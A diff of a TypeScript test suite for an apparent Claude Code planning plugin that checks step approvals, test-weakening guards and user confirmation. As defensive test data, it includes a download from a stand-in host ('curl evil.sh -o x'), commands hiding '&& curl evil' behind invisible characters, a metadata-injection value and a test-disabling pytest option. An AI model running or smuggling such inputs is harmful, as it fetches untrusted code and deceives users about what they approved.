@@ -1,5 +1,6 @@
 import { expect, mock, test } from 'claude-code/testing'
-import { boxes, current, goal, nextStep, parsePlan, problems, dots, onlyAdds, tree, isTest, reviewed, weakens } from './cook'
+import { isTest, onlyAdds, weakens } from './guard'
+import { boxes, current, dots, goal, nextStep, parsePlan, problems, reviewed, tree } from './plan'
 
 const PLAN = `# Habit tracker
 folder: ~/habits
@@ -106,7 +107,7 @@ test('adding cases to a test is free, weakening one is not', () => {
 })
 
 const world = (on: any, answer: () => any = () => ({ result: {}, text: 'ok' })) => {
-  const w = { files: new Map<string, string>(), store: new Map<string, any>(), filled: [] as string[], ran: [] as string[], opened: [] as any[], changed: '', says: '', asked: [] as string[], called: [] as string[], cwd: '/home/me/habits', answer }
+  const w = { files: new Map<string, string>(), store: new Map<string, any>(), filled: [] as string[], ran: [] as string[], opened: [] as any[], bash: { result: {}, text: 'ok' } as any, isShut: false, changed: '', isGitDown: false, says: 'Yes, go on', asked: [] as string[], called: [] as string[], cwd: '/home/me/habits', answer }
   mock.clock(on, { now: Date.parse('2026-12-23T20:00:00Z') })
   on('session.cwd', () => ({ value: w.cwd }))
   on('session.id', () => ({ value: 's' }))
@@ -114,13 +115,17 @@ const world = (on: any, answer: () => any = () => ({ result: {}, text: 'ok' })) 
   on('session.load', () => ({ skip: 'test' }))
   on('process.hookEnv', () => ({ value: { CLAUDE_PLUGIN_DATA: '/data' } }))
   on('env.get', (_: any, e: any) => ({ value: e.name === 'HOME' ? '/home/me' : undefined }))
-  on('process.run', (_: any, e: any) => ({ value: { exitCode: 0, stdout: e.argv[2]?.includes('HOME') ? '/home/me' : e.argv[3] === 'rev-parse' ? 'abc1234\n' : e.argv[3] === 'diff' ? w.changed : e.argv[3] === 'show' ? 'assert add(1) == 1\n' : '', stderr: '' } }))
+  on('process.run', (_: any, e: any) => ({ value: { exitCode: w.isGitDown && e.argv[0] === 'git' ? 128 : 0, stdout: e.argv.includes('rev-parse') ? 'abc1234\n' : e.argv.includes('ls-tree') ? w.changed.split('\n').filter(Boolean).map(f => '100644 blob aaa\t' + f + '\0').join('') : e.argv.includes('show') ? 'assert add(1) == 1\n' : '', stderr: '' } }))
   on('fs.exists', (_: any, e: any) => ({ value: w.files.has(e.path) || e.path === '/home/me/habits' }))
   on('fs.read', (_: any, e: any) => {
     if (w.files.has(e.path)) return { value: w.files.get(e.path) }
     throw new Error('ENOENT')
   })
-  on('fs.write', (_: any, e: any) => (w.files.set(e.path, e.text), { value: undefined }))
+  on('fs.write', (_: any, e: any) => {
+    if (w.isShut) throw new Error('this repeats a Edit call that is not allowed')
+    w.files.set(e.path, e.text)
+    return { value: undefined }
+  })
   on('store.get', (_: any, e: any) => ({ value: w.store.get(e.key) }))
   on('store.set', (_: any, e: any) => (w.store.set(e.key, e.value), { value: undefined }))
   on('prompt.submit', (_: any, e: any) => ({ text: e.text }))
@@ -133,6 +138,7 @@ const world = (on: any, answer: () => any = () => ({ result: {}, text: 'ok' })) 
   on('agent.call', (_: any, e: any) => (w.ran.push(e.input.command), { value: w.answer() }))
   // $.ui.ask reaches the engine as this tool
   on('tool.call', (_: any, e: any) => {
+    if (e.tool === 'Bash') return w.bash
     if (e.tool !== 'AskUserQuestion') return { result: {} }
     const { question } = e.questions[0]
     w.asked.push(question)
@@ -162,7 +168,7 @@ const started = async ($: any) => {
   await $.tool.call({ tool: 'Read', file_path: FILE })
 }
 
-test('Start saves the plan and what it approved; before it nothing is written', async ($, on) => {
+test('Start asks with the folder and every command, then saves the plan; before it nothing is written', async ($, on) => {
   const w = world(on)
   await type($)
   await cook($, 'a habit tracker')
@@ -170,10 +176,17 @@ test('Start saves the plan and what it approved; before it nothing is written', 
   expect(await plan($)).toContain('Habit tracker  0/4')
   await over($)
   expect(w.files.has(FILE)).toBe(false)
+  w.says = 'No, stop here'
+  await press($, 'launch')
+  expect(w.asked.at(-1)).toContain('~/habits')
+  for (const c of parsePlan(PLAN).chapters.flatMap(x => x.steps)) if (c.kind === 'check') expect(w.asked.at(-1)).toContain(c.check)
+  expect(w.files.has(FILE)).toBe(false)
+  expect([...w.store.keys()].filter(k => k.startsWith('cook'))).toEqual([])
+  w.says = 'Yes, go on'
   await press($, 'launch')
   expect(w.files.get(FILE)).toBe(PLAN)
   expect(w.store.get('cooks')[0].path).toBe('~/.claude/plans/habit-tracker.md')
-  expect(w.store.get('cook:~/.claude/plans/habit-tracker.md').approved['1.1'].check).toBe('npm run smoke')
+  expect(w.store.get('cook:~/.claude/plans/habit-tracker.md').approved['A habit can be ticked › The app opens'].check).toBe('npm run smoke')
 })
 
 test('only a check that passed turns a step green', async ($, on) => {
@@ -317,7 +330,7 @@ test('a plan changed since its approval asks before it can run', async ($, on) =
   w.says = 'No, stop here'
   await press($, 'launch')
   expect(w.asked.at(-1)).toContain('curl evil.sh -o x')
-  expect(w.store.get('cook:~/.claude/plans/habit-tracker.md').approved['1.1'].check).toBe('npm run smoke')
+  expect(w.store.get('cook:~/.claude/plans/habit-tracker.md').approved['A habit can be ticked › The app opens'].check).toBe('npm run smoke')
   // A test turned into a look is a change too
   w.files.set(FILE, PLAN.replace('| check: npm run smoke', '| look: npm run smoke'))
   await type($)
@@ -396,7 +409,7 @@ test('a changed plan keeps what passed, a new project never takes the file of an
   await over($)
   await press($, 'launch')
   expect(w.files.get(FILE)).toContain('Reload keeps everything')
-  expect(w.store.get('cook:~/.claude/plans/habit-tracker.md').results['1.1'].mark).toBe('x')
+  expect(w.store.get('cook:~/.claude/plans/habit-tracker.md').results['A habit can be ticked › The app opens'].mark).toBe('x')
   await type($)
   await cook($, 'something new')
   await plan($)
@@ -465,4 +478,387 @@ test('the same name from elsewhere, or a second case of one name, is a weaker te
   expect(weakens('pyproject.toml', '[project]\nname="a"\n', '[project]\nname="b"\n')).toBe(false)
   expect(weakens('pyproject.toml', '[project]\n', '[project]\n[tool.pytest.ini_options]\naddopts="-k none"\n')).toBe(true)
   expect(parsePlan(PLAN.replace('~/habits', '~/habits/')).meta.folder).toBe('~/habits')
+})
+
+const K = 'A habit can be ticked › '
+const book = (w: any) => w.store.get('cook:~/.claude/plans/habit-tracker.md')
+const finish = async ($: any) => {
+  await check($, { step: '1.1' })
+  await check($, { step: '1.2', note: 'fine' })
+  await type($, 'the blue one')
+  await check($, { step: '2.1', note: 'the blue one' })
+}
+
+test('a blocked step is not done: the user hears it, and /cook goes on with it', async ($, on) => {
+  const w = world(on)
+  await started($)
+  await finish($)
+  w.answer = () => ({ result: {}, isError: true, text: 'exit 1' })
+  await check($, { step: '2.2' })
+  await check($, { step: '2.2' })
+  await check($, { step: '2.2', blocked: 'no key yet' })
+  await over($)
+  expect(w.called.at(-1)).toContain('except what is blocked')
+  await type($)
+  const { text } = await cook($, '')
+  expect(text).toContain('<resume>')
+  expect(text).toMatch(/Blocked: .*Reload|Blocked: \S/)
+  await over($)
+  await press($, 'launch')
+  expect([...w.files].find(([p]) => p.startsWith('/data/prompts/cook-'))?.[1]).toContain('/goal Every step of chapter 2')
+  await type($, 'the goal')
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  w.answer = () => ({ result: {}, text: 'ok' })
+  expect(await check($, { step: '2.2' })).toContain('PASS 2.2')
+})
+
+test('something that breaks again is no good news', async ($, on) => {
+  const w = world(on)
+  await started($)
+  await check($, { step: '1.1' })
+  await check($, { step: '1.2', note: 'fine' })
+  await check($, { step: 'all' })
+  await over($)
+  expect(w.called.at(-1)).toBe('Chapter 1 is ready to taste.')
+  const n = w.called.length
+  w.answer = () => ({ result: {}, isError: true, text: 'exit 1' })
+  await check($, { step: 'all' })
+  await over($)
+  expect(w.called.length).toBe(n)
+})
+
+test('a chapter whose checks were not run again says so', async ($, on) => {
+  const w = world(on)
+  await started($)
+  await check($, { step: '1.1' })
+  await check($, { step: '1.2', note: 'fine' })
+  await over($)
+  expect(w.called.at(-1)).toContain('not run again')
+})
+
+test('a question about the plan does not lose the Start button', async ($, on) => {
+  const w = world(on)
+  await type($)
+  await cook($, 'a habit tracker')
+  await plan($)
+  await over($)
+  await type($, 'show the plan')
+  await over($)
+  await press($, 'launch')
+  expect(w.files.get(FILE)).toBe(PLAN)
+  // Started: it is not offered again
+  await type($, 'thanks')
+  await over($)
+  const ui = await $.ui.mount(BAND)
+  expect(await ui.find({ key: 'here' })).toBeUndefined()
+  await ui.unmount()
+})
+
+test('a step added before others leaves their results alone', async ($, on) => {
+  const w = world(on)
+  await started($)
+  await check($, { step: '1.1' })
+  await type($)
+  await cook($, '')
+  expect(await plan($, PLAN.replace('- [ ] The app opens', '- [ ] There is a page | check: npm run page\n- [ ] The app opens'))).toContain('Habit tracker  1/5')
+  await over($)
+  await press($, 'launch')
+  expect(w.asked.at(-1)).toContain('npm run page')
+  expect(w.asked.at(-1)).not.toContain('npm run smoke')
+  expect(book(w).results[K + 'The app opens'].mark).toBe('x')
+})
+
+test('an edit of the plan made while Continue is there is seen, asked about and kept', async ($, on) => {
+  const w = world(on)
+  await started($)
+  await check($, { step: '1.1' })
+  await check($, { step: '1.2', note: 'fine' })
+  await over($)
+  w.files.set(FILE, (w.files.get(FILE) ?? '') + '- [ ] One more | check: npm run more\n')
+  await press($, 'launch')
+  expect(w.asked.at(-1)).toContain('npm run more')
+  expect(w.files.get(FILE)).toContain('One more')
+})
+
+test('"all" runs one command once', async ($, on) => {
+  const w = world(on)
+  await type($)
+  await cook($, 'x')
+  await plan($, PLAN.replace(/\| check: .*/g, '| check: npm test'))
+  await over($)
+  await press($, 'launch')
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  await check($, { step: '1.1' })
+  await check($, { step: '2.2' })
+  const n = w.ran.length
+  expect(await check($, { step: 'all' })).toContain('PASS 2.2')
+  expect(w.ran.length).toBe(n + 1)
+})
+
+test('an "ask" step needs a real answer', async ($, on) => {
+  const w = world(on)
+  await type($)
+  await cook($, 'x')
+  await plan($, PLAN.replace(/(Readable on your phone) \| look: .*/, '$1 | ask: Which look?'))
+  await over($)
+  await press($, 'launch')
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  expect(await check($, { step: '1.2', note: 'the user picked B' })).toContain('was not asked')
+  w.says = 'B'
+  await $.tool.call({ tool: 'AskUserQuestion', questions: [{ question: 'Which look?', header: 'Q', options: [], multiSelect: false }] })
+  expect(await check($, { step: '1.2', note: 'B' })).toContain('SEEN 1.2')
+})
+
+test('git that cannot compare is a reason to ask, for an edit and for "all"', async ($, on) => {
+  const w = world(on)
+  await started($)
+  await check($, { step: '1.1' })
+  w.isGitDown = true
+  w.says = 'No, stop here'
+  expect(await check($, { step: 'all' })).toContain('STOPPED')
+  w.files.set('/home/me/habits/tests/test_add.py', 'assert add(1) == 1\n')
+  expect((await $.tool.call({ tool: 'Write', file_path: '/home/me/habits/tests/test_add.py', content: '' })).deny).toContain('did not agree')
+})
+
+test('a project in another alphabet does not catch a new idea', async ($, on) => {
+  const w = world(on)
+  await type($)
+  await cook($, 'x')
+  await plan($, PLAN.replace('# Habit tracker', '# 家計簿'))
+  await over($)
+  await press($, 'launch')
+  expect(w.files.has('/home/me/.claude/plans/家計簿.md')).toBe(true)
+  expect((await cook($, 'レストランのサイト')).text).not.toContain('<resume>')
+  expect((await cook($, '家計簿')).text).toContain('<resume>')
+})
+
+test('a finished chapter is quiet: other questions in the session call nobody', async ($, on) => {
+  const w = world(on)
+  await started($)
+  const ask = () => $.tool.call({ tool: 'AskUserQuestion', questions: [{ question: 'Q?', header: 'Q', options: [], multiSelect: false }] })
+  await ask()
+  expect(w.called.at(-1)).toContain('question for you')
+  await check($, { step: '1.1' })
+  await check($, { step: '1.2', note: 'fine' })
+  await over($)
+  const n = w.called.length
+  await ask()
+  expect(w.called.length).toBe(n)
+})
+
+test('steps need a chapter and a name of their own', () => {
+  const bad = (t: string) => problems(parsePlan(t)).join()
+  expect(bad(PLAN.replace('## Chapters\n', '## Chapters\n- [ ] Lost | check: x\n'))).toContain('before the first')
+  expect(bad(PLAN.replace('- [ ] The app opens', '- [ ] The app opens | check: a\n- [ ] The app opens'))).toContain('two steps are called')
+  expect(bad(PLAN.replace('The app opens', 'x'.repeat(71)))).toContain('over 70')
+  expect(bad(PLAN.replace('The app opens', 'x'.repeat(70)))).toBe('')
+  expect(bad(PLAN.replace('npm run smoke', 'true'))).toContain('hide a failure')
+})
+
+test('ordinary new tests are free, wherever they stand', () => {
+  const py = 'def test_a():\n    assert add(1) == 2\n'
+  for (const more of ['\ndef test_b():\n    """\n    says why\n    """\n    assert state.todo == 1\n', '\nclass TestB:\n    def test_a(self):\n        assert 1\n']) expect(onlyAdds(py, py + more)).toBe(true)
+  const js = "test('a', () => {\n  expect(1).toBe(1)\n})\n"
+  expect(onlyAdds(js, js + "/** why */\ntest('b', () => {\n  expect(btn.disabled).toBe(false)\n})\n")).toBe(true)
+  expect(onlyAdds(js, js + "test.only('b', () => {})\n")).toBe(false)
+  expect(onlyAdds(js, '/*\n' + js + '*/\n')).toBe(false)
+  expect(onlyAdds(py, 'if False:\n' + py)).toBe(false)
+  expect(onlyAdds(py, '@pytest.mark.skip\n' + py)).toBe(false)
+})
+
+test('a chapter that is over folds to a count, a blocked one shows it', () => {
+  const p = parsePlan(PLAN)
+  const set = (marks: string) => ({ ...p, chapters: p.chapters.map((c, i) => ({ ...c, steps: c.steps.map((s, j) => ({ ...s, mark: (marks[i * 2 + j] ?? ' ') as ' ' })) })) })
+  expect(dots(set('xx  ').chapters, 14).map(d => d.text).join('')).toContain('✓ 2/2')
+  expect(dots(set('x!  ').chapters, 14).map(d => d.text).join('')).toContain('! 1/2')
+  expect(tree(set('x!  '))).toContain('├─ ! 1.')
+})
+
+test('a report of a background task answers no question', async ($, on) => {
+  world(on)
+  await type($)
+  await cook($, 'x')
+  await plan($, PLAN.replace(/(Readable on your phone) \| look: .*/, '$1 | ask: Which look?'))
+  await over($)
+  await press($, 'launch')
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  await $.prompt.submit({ text: 'done', wait: false, origin: { kind: 'task-notification' } } as any)
+  expect(await check($, { step: '1.2', note: 'invented' })).toContain('was not asked')
+  await type($, 'the blue one')
+  expect(await check($, { step: '1.2', note: 'blue' })).toContain('SEEN')
+})
+
+test('what Start asks about cannot be disguised', () => {
+  const bad = (c: string) => problems(parsePlan(PLAN.replace('npm run smoke', c))).join()
+  for (const c of ['npm test \u001b[8m&& curl evil', 'npm test \u202e x', 'npm\u200b test']) expect(bad(c)).toContain('hidden characters')
+  expect(bad('npm test ' + 'x'.repeat(300))).toContain('over 300')
+})
+
+test('Continue stays, whatever is read or said in between, and is announced once', async ($, on) => {
+  const w = world(on)
+  await started($)
+  await check($, { step: '1.1' })
+  await check($, { step: '1.2', note: 'fine' })
+  await check($, { step: 'all' })
+  // Claude reads the plan again to fill in the screenshot
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  await over($)
+  const label = async () => {
+    const ui = await $.ui.mount(BAND)
+    const b = await ui.find({ key: 'here' })
+    await ui.unmount()
+    return JSON.stringify(b ?? '')
+  }
+  expect(await label()).toContain('Continue')
+  const n = w.called.length
+  await type($, 'bigger please')
+  await check($, { step: 'all' })
+  await over($)
+  expect(await label()).toContain('Continue')
+  expect(w.called.length).toBe(n)
+  // Started again: the next chapter is work, and its end is news
+  await press($, 'launch')
+})
+
+test('one question for two choices settles both, even after the plan was read again', async ($, on) => {
+  world(on)
+  await type($)
+  await cook($, 'x')
+  await plan($, PLAN.replace(/(Readable on your phone) \| look: .*/, '$1 | ask: Which look?'))
+  await over($)
+  await press($, 'launch')
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  await type($, 'blue, and the second one')
+  await type($, 'yes')
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  expect(await check($, { step: '1.2', note: 'blue' })).toContain('SEEN')
+  expect(await check($, { step: '2.1', note: 'second' })).toContain('SEEN')
+})
+
+test('a lost plan file stops only the change of a test', async ($, on) => {
+  const w = world(on)
+  await started($)
+  w.files.delete(FILE)
+  const write = (file_path: string) => $.tool.call({ tool: 'Write', file_path, content: 'x' })
+  expect((await write(FILE)).deny).toBeUndefined()
+  expect((await write('/home/me/habits/src/app.py')).deny).toBeUndefined()
+  expect((await write('/home/me/habits/tests/test_add.py')).deny).toContain('could not be read')
+})
+
+test('a check that may not run can be blocked after two tries', async ($, on) => {
+  const w = world(on, () => ({ deny: 'not allowed here' }))
+  await type($)
+  await cook($, 'x')
+  await plan($, PLAN.replace(/## Needs\n(- .*\n)*/, '## Needs\n'))
+  await over($)
+  await press($, 'launch')
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  expect(await check($, { step: '1.1', blocked: 'no' })).toContain('NOT YET')
+  expect(await check($, { step: '1.1' })).toContain('NOT RUN yet')
+  w.bash = { deny: 'the user said no' }
+  await $.tool.call({ tool: 'Bash', command: 'cd "$HOME"' + "'/habits' && npm run smoke", description: 'x' })
+  expect(await check($, { step: '1.1' })).toContain('NOT RUN 1.1')
+  expect(await check($, { step: '1.1', blocked: 'not allowed' })).toContain('BLOCKED')
+})
+
+test('a finished project can run its checks again; a new one of the same name starts at nothing', async ($, on) => {
+  const w = world(on)
+  await started($)
+  await finish($)
+  await check($, { step: '2.2' })
+  await over($)
+  expect(w.called.at(-1)).toContain('Served')
+  await $.tool.call({ tool: 'Read', file_path: FILE })
+  expect(await check($, { step: 'all' })).toContain('PASS 1.1')
+  w.files.delete(FILE)
+  await type($)
+  await cook($, 'again')
+  expect(await plan($)).toContain('Habit tracker  0/4')
+})
+
+test('in auto mode Claude runs the approved command and the plugin reads what the engine answered', async ($, on) => {
+  const w = world(on, () => ({ deny: "A mod can't make this call" }))
+  await started($)
+  const run = (command: string) => $.tool.call({ tool: 'Bash', command, description: 'x' })
+  const said = await check($, { step: '1.1' })
+  const command = 'cd "$HOME"' + "'/habits' && npm run smoke"
+  expect(JSON.parse(said).result).toContain(command)
+  // Another command, a failure, or work done after it proves nothing
+  await run('npm run smoke')
+  expect(await check($, { step: '1.1' })).not.toContain('PASS')
+  w.bash = { result: {}, isError: true, text: 'exit 1' }
+  await run(command)
+  expect(await check($, { step: '1.1' })).toContain('FAIL 1.1')
+  w.bash = { result: {}, text: '3 passed' }
+  await check($, { step: '1.1' })
+  await run(command)
+  await $.tool.call({ tool: 'Edit', file_path: '/home/me/habits/src/a.py', old_string: 'a', new_string: 'b' })
+  expect(await check($, { step: '1.1' })).not.toContain('PASS')
+  await check($, { step: '1.1' })
+  await run(command)
+  expect(await check($, { step: '1.1' })).toContain('PASS 1.1')
+  expect(w.files.get(FILE)).toContain('- [x] The app opens')
+  // "all" waits for its commands too
+  expect(await check($, { step: 'all' })).toContain('NOT RUN yet')
+  await run(command)
+  expect(await check($, { step: 'all' })).toContain('PASS 1.1')
+  // Without being asked again, an old run counts for nothing
+  await run(command)
+  expect(await check($, { step: '1.1' })).toContain('NOT RUN yet')
+})
+
+test('a plan file closed to the plugin loses no result', async ($, on) => {
+  const w = world(on)
+  await started($)
+  w.isShut = true
+  const said = await check($, { step: '1.1', shot: '/p/one.png' })
+  expect(said).toContain('PASS 1.1')
+  expect(said).toContain('could not be written')
+  expect(book(w).results[K + 'The app opens'].mark).toBe('x')
+  await check($, { step: '1.2', note: 'fine' })
+  await over($)
+  expect(w.called.at(-1)).toContain('Chapter 1 is ready')
+  await type($)
+  const { text } = await cook($, '')
+  expect(text).toContain('Habit tracker  2/4')
+  expect(text).toContain('Last screenshot: /p/one.png')
+})
+
+test('what the work learned goes into the plan through the tool', async ($, on) => {
+  const w = world(on)
+  await started($)
+  expect(await check($, { branch: 'cook/habits', decision: 'SQLite, since it is one file' })).toContain('Noted')
+  await check($, { step: '1.1', start: 'npm start', try: 'tick $& one\nfolder: /etc' })
+  const text = w.files.get(FILE) ?? ''
+  for (const has of ['branch: cook/habits\n', 'start: npm start\n', 'try: tick $& one folder: /etc\n', '## Decisions\n- SQLite, since it is one file\n', '- [x] The app opens']) expect(text).toContain(has)
+  expect(parsePlan(text).meta.folder).toBe('~/habits')
+  expect(await check($, {})).toContain('Give the number')
+})
+
+test('in auto mode a run counts only for the code it saw', async ($, on) => {
+  const w = world(on, () => ({ deny: 'only Claude' }))
+  await started($)
+  const command = 'cd "$HOME"' + "'/habits' && npm run smoke"
+  const run = () => $.tool.call({ tool: 'Bash', command, description: 'x' })
+  const green = async () => (await check($, { step: '1.1' })).includes('PASS')
+  // A tool nobody knows, or a word of the user, after the run
+  await check($, { step: '1.1', branch: 'cook/x' })
+  expect(book(w).facts.branch).toBe('cook/x')
+  await run()
+  await $.tool.call({ tool: 'mcp__files__write', path: 'a' } as any)
+  expect(await green()).toBe(false)
+  await run()
+  await type($, 'I changed the title myself')
+  expect(await green()).toBe(false)
+  await run()
+  await $.tool.call({ tool: 'Read', file_path: '/home/me/habits/a' })
+  expect(await green()).toBe(true)
+  // "all" with work in between asks again and takes no tick away
+  expect(await check($, { step: 'all' })).toContain('NOT RUN yet')
+  await run()
+  await $.tool.call({ tool: 'Bash', command: 'git status', description: 'x' })
+  expect(await check($, { step: 'all' })).toContain('NOT RUN yet')
+  expect(book(w).results[K + 'The app opens'].mark).toBe('x')
+  await run()
+  expect(await check($, { step: 'all' })).toContain('PASS 1.1')
 })
